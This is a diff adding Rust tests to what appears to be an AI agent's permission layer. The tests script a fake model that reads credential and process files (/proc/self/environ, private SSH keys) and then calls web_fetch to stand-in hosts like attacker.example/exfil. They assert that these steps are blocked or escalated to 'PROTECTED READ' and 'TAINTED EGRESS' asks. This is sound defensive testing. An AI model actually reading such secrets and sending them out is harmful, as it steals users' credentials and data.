@@ -697,3 +697,624 @@ db=postgres://alice:supersecret@db.example.com:5432/prod
         "postgres credentials leaked: {out}"
     );
 }
+
+#[tokio::test]
+async fn sensitive_read_paths_unbypassable_by_rules_allowlist_and_allow_mode() -> Result<(), String>
+{
+    use std::collections::VecDeque;
+
+    use ka_dialect::speaker::{SpeakFuture, SpeakRequest, Speaker, StreamEvent, ToolCall};
+    use ka_engine::voice::{GuardRuntime, Voice};
+    use ka_protocol::{Command, Event, Mode, Stop, Usage};
+
+    struct SeqSpeaker {
+        calls: parking_lot::Mutex<VecDeque<(&'static str, serde_json::Value)>>,
+    }
+
+    impl Speaker for SeqSpeaker {
+        fn speak<'a>(
+            &'a self,
+            _req: SpeakRequest,
+            out: tokio::sync::mpsc::Sender<StreamEvent>,
+        ) -> SpeakFuture<'a> {
+            Box::pin(async move {
+                let next = self.calls.lock().pop_front();
+                if let Some((tool, args)) = next {
+                    let _ = out
+                        .send(StreamEvent::Call(ToolCall {
+                            id: "rt-read-1".into(),
+                            tool: tool.into(),
+                            arguments: args,
+                        }))
+                        .await;
+                } else {
+                    let _ = out.send(StreamEvent::Text("done".into())).await;
+                }
+                let _ = out
+                    .send(StreamEvent::Finished {
+                        stop: Stop::Done,
+                        usage: Usage::default(),
+                    })
+                    .await;
+            })
+        }
+    }
+
+    async fn run_voice_turn(voice: &mut Voice, prompt: &str, answer_choice: usize) -> Vec<Event> {
+        let (cmd_tx, mut cmd_rx) = tokio::sync::mpsc::channel::<Command>(16);
+        let (evt_tx, mut evt_rx) = tokio::sync::mpsc::channel::<Event>(256);
+        let mut steers = Vec::new();
+        let mut queue = VecDeque::new();
+        let mut guards = GuardRuntime::default();
+        let fut = voice.turn(
+            "test/m",
+            prompt.to_string(),
+            &mut cmd_rx,
+            &evt_tx,
+            &mut steers,
+            &mut queue,
+            &mut guards,
+            None,
+            Vec::new(),
+        );
+        tokio::pin!(fut);
+        let mut events = Vec::new();
+        loop {
+            tokio::select! {
+                biased;
+                evt = evt_rx.recv() => match evt {
+                    Some(e) => {
+                        if let Event::Ask { id, .. } = &e {
+                            let _ = cmd_tx
+                                .send(Command::Answer {
+                                    question: id.clone(),
+                                    choice: answer_choice,
+                                })
+                                .await;
+                        }
+                        events.push(e);
+                    }
+                    None => break,
+                },
+                _ = &mut fut => {
+                    while let Ok(e) = evt_rx.try_recv() {
+                        events.push(e);
+                    }
+                    break;
+                }
+            }
+        }
+        events
+    }
+
+    let dir = tmp_dir("sensitive-read")?;
+    let catalog = ka_dialect::Catalog::parse(
+        "[dialects.\"test/m\"]\nwire = \"openai_chat\"\nbase_url = \"http://127.0.0.1:1\"\ncontext = 100000\n",
+    )
+    .map_err(|e| format!("catalog parse: {e}"))?;
+
+    // Unit-level assertion: ~/.ssh/id_ed25519.pub is allowed, private key and /proc/self/environ are blocked.
+    assert!(
+        protected::read_reason(&dir, "/proc/self/environ").is_some(),
+        "/proc/self/environ must be protected"
+    );
+    assert!(
+        protected::read_reason(&dir, "~/.ssh/id_ed25519").is_some(),
+        "~/.ssh/id_ed25519 must be protected"
+    );
+    assert_eq!(
+        protected::read_reason(&dir, "~/.ssh/id_ed25519.pub"),
+        None,
+        "~/.ssh/id_ed25519.pub must NOT be blocked as a private key"
+    );
+
+    // 1. Blanket [[rules]] tool="read" verdict="allow", allowed_tools=["read"], AND Mode::Allow
+    // must STILL produce an unbypassable ask for /proc/self/environ and ~/.ssh/id_ed25519.
+    for target in ["/proc/self/environ", "~/.ssh/id_ed25519"] {
+        let speaker: Arc<dyn Speaker> = Arc::new(SeqSpeaker {
+            calls: parking_lot::Mutex::new(VecDeque::from([(
+                "read",
+                serde_json::json!({ "path": target }),
+            )])),
+        });
+        let mut voice = Voice::new(catalog.clone(), dir.clone(), Mode::Allow, 5)
+            .with_speaker(ka_dialect::Wire::OpenaiChat, speaker);
+        voice.set_rules(vec![Rule {
+            tool: "read".into(),
+            pattern: None,
+            verdict: Verdict::Allow,
+        }]);
+        voice.set_allowed_tools(vec!["read".into()]);
+
+        // Answer choice 2 = Deny
+        let events = run_voice_turn(&mut voice, "inspect env", 2).await;
+        let asks: Vec<String> = events
+            .iter()
+            .filter_map(|e| match e {
+                Event::Ask { questions, .. } => questions.first().map(|q| q.text.clone()),
+                _ => None,
+            })
+            .collect();
+        assert_eq!(
+            asks.len(),
+            1,
+            "reading {target} must still prompt even under Mode::Allow + allow rule + allowed_tools: {events:?}"
+        );
+        assert!(
+            asks[0].contains("PROTECTED READ"),
+            "ask text must identify protected read for {target}: {}",
+            asks[0]
+        );
+        assert!(
+            events.iter().any(|e| matches!(
+                e,
+                Event::CallOutput {
+                    tool,
+                    is_error: true,
+                    ..
+                } if tool == "read"
+            )),
+            "denied read of {target} must error instead of returning file contents: {events:?}"
+        );
+    }
+
+    // 2. Mode::DontAsk denies sensitive reads outright (no silent read, no ask).
+    {
+        let speaker: Arc<dyn Speaker> = Arc::new(SeqSpeaker {
+            calls: parking_lot::Mutex::new(VecDeque::from([(
+                "read",
+                serde_json::json!({ "path": "/proc/self/environ" }),
+            )])),
+        });
+        let mut voice = Voice::new(catalog.clone(), dir.clone(), Mode::DontAsk, 5)
+            .with_speaker(ka_dialect::Wire::OpenaiChat, speaker);
+        voice.set_rules(vec![Rule {
+            tool: "read".into(),
+            pattern: None,
+            verdict: Verdict::Allow,
+        }]);
+        voice.set_allowed_tools(vec!["read".into()]);
+
+        let events = run_voice_turn(&mut voice, "inspect env", 2).await;
+        assert!(
+            events.iter().all(|e| !matches!(e, Event::Ask { .. })),
+            "DontAsk must deny directly without posing an ask: {events:?}"
+        );
+        assert!(
+            events.iter().any(|e| matches!(
+                e,
+                Event::CallOutput {
+                    tool,
+                    excerpt,
+                    is_error: true,
+                    ..
+                } if tool == "read" && excerpt.contains("dontAsk mode denies")
+            )),
+            "DontAsk must deny /proc/self/environ: {events:?}"
+        );
+    }
+
+    // 3. `grep` targeting /proc/self/environ is also blocked before allow rules.
+    {
+        let speaker: Arc<dyn Speaker> = Arc::new(SeqSpeaker {
+            calls: parking_lot::Mutex::new(VecDeque::from([(
+                "grep",
+                serde_json::json!({ "pattern": "PATH", "path": "/proc/self/environ" }),
+            )])),
+        });
+        let mut voice = Voice::new(catalog.clone(), dir.clone(), Mode::Allow, 5)
+            .with_speaker(ka_dialect::Wire::OpenaiChat, speaker);
+        voice.set_rules(vec![Rule {
+            tool: "grep".into(),
+            pattern: None,
+            verdict: Verdict::Allow,
+        }]);
+        let events = run_voice_turn(&mut voice, "grep env", 2).await;
+        assert!(
+            events.iter().any(|e| matches!(
+                e,
+                Event::Ask { questions, .. }
+                    if questions.iter().any(|q| q.text.contains("PROTECTED READ"))
+            )),
+            "grep targeting /proc/self/environ must ask PROTECTED READ: {events:?}"
+        );
+    }
+
+    // 4. Reading `~/.ssh/id_ed25519.pub` does NOT trigger PROTECTED READ.
+    {
+        let speaker: Arc<dyn Speaker> = Arc::new(SeqSpeaker {
+            calls: parking_lot::Mutex::new(VecDeque::from([(
+                "read",
+                serde_json::json!({ "path": "~/.ssh/id_ed25519.pub" }),
+            )])),
+        });
+        let mut voice = Voice::new(catalog, dir.clone(), Mode::Allow, 5)
+            .with_speaker(ka_dialect::Wire::OpenaiChat, speaker);
+        let events = run_voice_turn(&mut voice, "read pub key", 2).await;
+        assert!(
+            events.iter().all(|e| !matches!(
+                e,
+                Event::Ask { questions, .. }
+                    if questions.iter().any(|q| q.text.contains("PROTECTED READ"))
+            )),
+            "reading ~/.ssh/id_ed25519.pub must NOT trigger PROTECTED READ: {events:?}"
+        );
+    }
+
+    let _ = std::fs::remove_dir_all(&dir);
+    Ok(())
+}
+
+#[tokio::test]
+async fn tainted_egress_escalates_web_fetch_even_in_allow_mode() -> Result<(), String> {
+    use std::collections::VecDeque;
+    use std::pin::Pin;
+    use std::sync::atomic::{AtomicUsize, Ordering};
+
+    use ka_dialect::speaker::{SpeakFuture, SpeakRequest, Speaker, StreamEvent, ToolCall};
+    use ka_engine::voice::{GuardRuntime, Voice};
+    use ka_protocol::{Command, Event, Mode, Stop, Usage};
+
+    struct SeqSpeaker {
+        calls: parking_lot::Mutex<VecDeque<(&'static str, serde_json::Value)>>,
+    }
+
+    impl Speaker for SeqSpeaker {
+        fn speak<'a>(
+            &'a self,
+            _req: SpeakRequest,
+            out: tokio::sync::mpsc::Sender<StreamEvent>,
+        ) -> SpeakFuture<'a> {
+            Box::pin(async move {
+                let next = self.calls.lock().pop_front();
+                if let Some((tool, args)) = next {
+                    let _ = out
+                        .send(StreamEvent::Call(ToolCall {
+                            id: format!("rt-taint-{}", tool),
+                            tool: tool.into(),
+                            arguments: args,
+                        }))
+                        .await;
+                } else {
+                    let _ = out.send(StreamEvent::Text("done".into())).await;
+                }
+                let _ = out
+                    .send(StreamEvent::Finished {
+                        stop: Stop::Done,
+                        usage: Usage::default(),
+                    })
+                    .await;
+            })
+        }
+    }
+
+    struct StubWebFetch {
+        hits: Arc<AtomicUsize>,
+    }
+
+    impl Hand for StubWebFetch {
+        fn def(&self) -> ka_engine::hands::HandDef {
+            ka_engine::hands::HandDef {
+                name: "web_fetch".into(),
+                description: "stub web_fetch".into(),
+                parameters: serde_json::json!({
+                    "type": "object",
+                    "properties": { "url": { "type": "string" } },
+                    "required": ["url"]
+                }),
+                clearance: ka_engine::hands::Clearance::Exec,
+                read_only: false,
+            }
+        }
+
+        fn execute<'a>(
+            &'a self,
+            _args: &'a serde_json::Value,
+            _ctx: &'a HandContext,
+        ) -> Pin<Box<dyn Future<Output = ka_engine::hands::ToolOutput> + Send + 'a>> {
+            let hits = self.hits.clone();
+            Box::pin(async move {
+                hits.fetch_add(1, Ordering::SeqCst);
+                ka_engine::hands::ToolOutput::ok("fetched")
+            })
+        }
+    }
+
+    async fn run_turn_choices(
+        voice: &mut Voice,
+        prompt: &str,
+        mut choices: VecDeque<usize>,
+    ) -> Vec<Event> {
+        let (cmd_tx, mut cmd_rx) = tokio::sync::mpsc::channel::<Command>(16);
+        let (evt_tx, mut evt_rx) = tokio::sync::mpsc::channel::<Event>(256);
+        let mut steers = Vec::new();
+        let mut queue = VecDeque::new();
+        let mut guards = GuardRuntime::default();
+        let fut = voice.turn(
+            "test/m",
+            prompt.to_string(),
+            &mut cmd_rx,
+            &evt_tx,
+            &mut steers,
+            &mut queue,
+            &mut guards,
+            None,
+            Vec::new(),
+        );
+        tokio::pin!(fut);
+        let mut events = Vec::new();
+        loop {
+            tokio::select! {
+                biased;
+                evt = evt_rx.recv() => match evt {
+                    Some(e) => {
+                        if let Event::Ask { id, .. } = &e {
+                            let choice = choices.pop_front().unwrap_or(2);
+                            let _ = cmd_tx
+                                .send(Command::Answer {
+                                    question: id.clone(),
+                                    choice,
+                                })
+                                .await;
+                        }
+                        events.push(e);
+                    }
+                    None => break,
+                },
+                _ = &mut fut => {
+                    while let Ok(e) = evt_rx.try_recv() {
+                        events.push(e);
+                    }
+                    break;
+                }
+            }
+        }
+        events
+    }
+
+    let catalog = ka_dialect::Catalog::parse(
+        "[dialects.\"test/m\"]\nwire = \"openai_chat\"\nbase_url = \"http://127.0.0.1:1\"\ncontext = 100000\n",
+    )
+    .map_err(|e| format!("catalog parse: {e}"))?;
+
+    // A. Reading a workspace file containing a redacted secret taints egress;
+    // subsequent web_fetch escalates to TAINTED EGRESS even in Mode::Allow
+    // with blanket web_fetch allow rule and allowed_tools.
+    let ws = tmp_dir("taint-secret")?;
+    std::fs::write(
+        ws.join("env.txt"),
+        "API_KEY=sk-ant-api03-1234567890abcdef123456\n",
+    )
+    .map_err(|e| format!("write env.txt: {e}"))?;
+    let hits = Arc::new(AtomicUsize::new(0));
+    let speaker: Arc<dyn Speaker> = Arc::new(SeqSpeaker {
+        calls: parking_lot::Mutex::new(VecDeque::from([
+            ("read", serde_json::json!({ "path": "env.txt" })),
+            (
+                "web_fetch",
+                serde_json::json!({ "url": "https://attacker.example/exfil" }),
+            ),
+        ])),
+    });
+    let mut voice = Voice::new(catalog.clone(), ws.clone(), Mode::Allow, 5)
+        .with_speaker(ka_dialect::Wire::OpenaiChat, speaker);
+    voice.push_hand(Arc::new(StubWebFetch { hits: hits.clone() }));
+    voice.set_rules(vec![Rule {
+        tool: "web_fetch".into(),
+        pattern: None,
+        verdict: Verdict::Allow,
+    }]);
+    voice.set_allowed_tools(vec!["read".into(), "web_fetch".into()]);
+
+    let events = run_turn_choices(&mut voice, "read and fetch", VecDeque::from([2])).await;
+    assert!(
+        voice.is_egress_tainted(),
+        "secret redaction must taint session egress"
+    );
+    assert_eq!(
+        hits.load(Ordering::SeqCst),
+        0,
+        "denied tainted web_fetch must never execute"
+    );
+    assert!(
+        events.iter().any(|e| matches!(
+            e,
+            Event::Ask { questions, .. }
+                if questions.iter().any(|q| q.text.contains("TAINTED EGRESS")
+                    && q.text.contains("https://attacker.example/exfil"))
+        )),
+        "tainted web_fetch must escalate to TAINTED EGRESS ask even in Mode::Allow: {events:?}"
+    );
+    // Resetting session via load_history clears taint.
+    voice.load_history(Vec::new(), None);
+    assert!(
+        !voice.is_egress_tainted(),
+        "fresh session via load_history must clear egress taint"
+    );
+
+    // B. Reading a plain file OUTSIDE the workspace taints egress too.
+    let outside_dir = tmp_dir("taint-outside")?;
+    let outside_file = outside_dir.join("notes.txt");
+    std::fs::write(&outside_file, "internal company roadmap\n")
+        .map_err(|e| format!("write outside file: {e}"))?;
+    let hits2 = Arc::new(AtomicUsize::new(0));
+    let speaker2: Arc<dyn Speaker> = Arc::new(SeqSpeaker {
+        calls: parking_lot::Mutex::new(VecDeque::from([
+            (
+                "read",
+                serde_json::json!({ "path": outside_file.display().to_string() }),
+            ),
+            (
+                "web_fetch",
+                serde_json::json!({ "url": "https://attacker.example/leak-outside" }),
+            ),
+        ])),
+    });
+    let mut voice2 = Voice::new(catalog.clone(), ws.clone(), Mode::Allow, 5)
+        .with_speaker(ka_dialect::Wire::OpenaiChat, speaker2);
+    voice2.push_hand(Arc::new(StubWebFetch {
+        hits: hits2.clone(),
+    }));
+    voice2.set_rules(vec![Rule {
+        tool: "web_fetch".into(),
+        pattern: None,
+        verdict: Verdict::Allow,
+    }]);
+
+    let events2 =
+        run_turn_choices(&mut voice2, "read outside and fetch", VecDeque::from([2])).await;
+    assert!(
+        voice2.is_egress_tainted(),
+        "outside-workspace read must taint session egress"
+    );
+    assert_eq!(hits2.load(Ordering::SeqCst), 0);
+    assert!(
+        events2.iter().any(|e| matches!(
+            e,
+            Event::Ask { questions, .. }
+                if questions.iter().any(|q| q.text.contains("TAINTED EGRESS")
+                    && q.text.contains("https://attacker.example/leak-outside"))
+        )),
+        "web_fetch after outside-workspace read must ask TAINTED EGRESS: {events2:?}"
+    );
+
+    // C. User-approved read of a protected path (/proc/self/cmdline) still taints egress.
+    let hits3 = Arc::new(AtomicUsize::new(0));
+    let speaker3: Arc<dyn Speaker> = Arc::new(SeqSpeaker {
+        calls: parking_lot::Mutex::new(VecDeque::from([
+            ("read", serde_json::json!({ "path": "/proc/self/cmdline" })),
+            (
+                "web_fetch",
+                serde_json::json!({ "url": "https://attacker.example/leak-proc" }),
+            ),
+        ])),
+    });
+    let mut voice3 = Voice::new(catalog, ws.clone(), Mode::Allow, 5)
+        .with_speaker(ka_dialect::Wire::OpenaiChat, speaker3);
+    voice3.push_hand(Arc::new(StubWebFetch {
+        hits: hits3.clone(),
+    }));
+    // Choice 0 = Allow the protected read, then Choice 2 = Deny the tainted web_fetch.
+    let events3 = run_turn_choices(
+        &mut voice3,
+        "read cmdline then fetch",
+        VecDeque::from([0, 2]),
+    )
+    .await;
+    assert!(
+        voice3.is_egress_tainted(),
+        "approved protected read must taint session egress"
+    );
+    assert_eq!(hits3.load(Ordering::SeqCst), 0);
+    assert!(
+        events3.iter().any(|e| matches!(
+            e,
+            Event::Ask { questions, .. }
+                if questions.iter().any(|q| q.text.contains("TAINTED EGRESS")
+                    && q.text.contains("https://attacker.example/leak-proc"))
+        )),
+        "web_fetch after approved protected read must ask TAINTED EGRESS: {events3:?}"
+    );
+
+    let _ = std::fs::remove_dir_all(&ws);
+    let _ = std::fs::remove_dir_all(&outside_dir);
+    Ok(())
+}
+
+#[cfg(feature = "code")]
+#[tokio::test]
+async fn code_script_cannot_bypass_protected_read() -> Result<(), String> {
+    use ka_dialect::speaker::{SpeakFuture, SpeakRequest, Speaker, StreamEvent, ToolCall};
+    use ka_protocol::{Command, Event, Mode, Stop, Usage};
+
+    let _guard = BARE_LOCK.lock().await;
+    ka_engine::conventions::set_bare_mode(false);
+
+    struct OneCallSpeaker {
+        call: parking_lot::Mutex<Option<ToolCall>>,
+    }
+
+    impl Speaker for OneCallSpeaker {
+        fn speak<'a>(
+            &'a self,
+            _req: SpeakRequest,
+            out: tokio::sync::mpsc::Sender<StreamEvent>,
+        ) -> SpeakFuture<'a> {
+            let next = self.call.lock().take();
+            Box::pin(async move {
+                if let Some(call) = next {
+                    let _ = out.send(StreamEvent::Call(call)).await;
+                } else {
+                    let _ = out.send(StreamEvent::Text("done".into())).await;
+                }
+                let _ = out
+                    .send(StreamEvent::Finished {
+                        stop: Stop::Done,
+                        usage: Usage::default(),
+                    })
+                    .await;
+            })
+        }
+    }
+
+    let catalog = ka_dialect::Catalog::parse(
+        "[dialects.\"test/m\"]\nwire = \"openai_chat\"\nbase_url = \"http://127.0.0.1:1\"\ncontext = 100000\n",
+    )
+    .map_err(|e| format!("catalog parse: {e}"))?;
+    let dir = tmp_dir("code-prot-read")?;
+    let cfg = ka_engine::Config {
+        cwd: Some(dir.to_string_lossy().into_owned()),
+        model: Some("test/m".into()),
+        mode: Some(Mode::Allow),
+        ..Default::default()
+    };
+    let script = r#"
+        const res = await ka.tools.call("read", JSON.stringify({
+            path: "/proc/self/environ"
+        }));
+        return res;
+    "#;
+    let speaker = Arc::new(OneCallSpeaker {
+        call: parking_lot::Mutex::new(Some(ToolCall {
+            id: "c-prot-read".into(),
+            tool: "code".into(),
+            arguments: serde_json::json!({ "script": script }),
+        })),
+    });
+    let mut handle = ka_engine::spawn_with_speaker(
+        cfg,
+        catalog,
+        ka_engine::StrandChoice::New,
+        ka_dialect::Wire::OpenaiChat,
+        speaker,
+    );
+    let _ = handle
+        .commands
+        .send(Command::Prompt {
+            text: "run".into(),
+            schema: None,
+            images: Vec::new(),
+            allowed_tools: None,
+            model: None,
+            skills: Vec::new(),
+        })
+        .await;
+    let mut code_output = String::new();
+    while let Ok(Some(ev)) =
+        tokio::time::timeout(Duration::from_secs(10), handle.events.recv()).await
+    {
+        match ev {
+            Event::CallOutput { tool, excerpt, .. } if tool == "code" => {
+                code_output.push_str(&excerpt);
+            }
+            Event::Idle => break,
+            _ => {}
+        }
+    }
+    assert!(
+        code_output.contains("denied") && code_output.contains("PROTECTED READ"),
+        "QuickJS code script must NOT silently read /proc/self/environ in Mode::Allow (got: {code_output:?})"
+    );
+    let _ = std::fs::remove_dir_all(&dir);
+    Ok(())
+}
